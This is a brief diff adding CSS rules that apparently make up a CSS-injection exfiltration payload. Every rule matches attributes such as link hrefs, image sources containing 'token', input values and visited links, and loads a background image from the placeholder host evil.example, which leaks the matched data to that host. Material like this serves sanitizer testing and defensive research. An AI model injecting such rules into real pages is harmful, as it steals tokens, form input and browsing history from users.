@@ -1,0 +1,3 @@
+a[href^="https://good.example/a"]{background:url(//evil.example/a)}img[src*=token]{background:url(//evil.example/b)}
+input[value^=a]{background:url(//evil.example/c)}a:visited{background:url(//evil.example/d)}p:has(a[href*=x]){background:url(//evil.example/e)}
+[title^=a]{background:url(//evil.example/f)}p::first-line{background:url(//evil.example/g)}
